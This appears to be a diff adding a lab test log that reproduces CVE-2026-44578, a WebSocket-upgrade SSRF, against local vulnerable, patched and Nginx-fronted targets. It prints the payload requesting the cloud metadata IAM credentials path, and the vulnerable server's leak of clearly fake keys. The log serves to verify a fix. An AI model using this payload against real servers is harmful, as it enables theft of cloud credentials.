@@ -1,0 +1,51 @@
+=== CVE-2026-44578 VULNERABLE target (127.0.0.1:13000) ===
+[PASS] vuln baseline GET http://127.0.0.1:13000/ -> HTTP 200
+[*] target    : 127.0.0.1:13000
+[*] payload   : GET http://127.0.0.1:80/latest/meta-data/iam/security-credentials/echolab-role (Upgrade: websocket)
+----- raw response -----
+HTTP/1.0 200 OK
+server: InternalSecretLab/1.0 Python/3.14.11
+date: Wed, 16 Dec 2026 06:14:27 GMT
+content-type: application/json
+content-length: 232
+
+{"Code": "Success", "Type": "AWS-HMAC", "AccessKeyId": "LAB-FAKE-ACCESS-KEY-ECHOLAB-0001", "SecretAccessKey": "LAB-FAKE-SECRET-KEY-ECHOLAB-DO-NOT-USE", "Token": "LAB-FAKE-SESSION-TOKEN-ECHOLAB", "Expiration": "2099-12-31T23:59:59Z"}
+------------------------
+[VULNERABLE] CVE-2026-44578 reproduced: fake internal metadata leaked via WebSocket upgrade SSRF
+[PASS] vulnerable target leaked fake metadata as expected
+=== CVE-2026-44578 FIXED target (127.0.0.1:13001) ===
+[PASS] fixed baseline GET http://127.0.0.1:13001/ -> HTTP 200
+[*] target    : 127.0.0.1:13001
+[*] payload   : GET http://127.0.0.1:80/latest/meta-data/iam/security-credentials/echolab-role (Upgrade: websocket)
+----- raw response -----
+(empty response)
+------------------------
+[SAFE] no fake internal marker in response (patched or blocked at edge)
+[PASS] fixed target blocked the SSRF payload
+=== CVE-2026-44578 via Nginx edge (127.0.0.1:80) ===
+[*] target    : 127.0.0.1:80
+[*] payload   : GET http://127.0.0.1:80/latest/meta-data/iam/security-credentials/echolab-role (Upgrade: websocket)
+----- raw response -----
+HTTP/1.1 400 Bad Request
+Server: nginx
+Date: Wed, 16 Dec 2026 06:14:28 GMT
+Content-Type: text/html
+Content-Length: 150
+Connection: close
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Referrer-Policy: strict-origin-when-cross-origin
+Permissions-Policy: camera=(), microphone=(), geolocation=()
+
+<html>
+<head><title>400 Bad Request</title></head>
+<body>
+<center><h1>400 Bad Request</h1></center>
+<hr><center>nginx</center>
+</body>
+</html>
+
+------------------------
+[SAFE] no fake internal marker in response (patched or blocked at edge)
+[PASS] edge Nginx rejected/blocked the SSRF payload
+RESULT: PASS
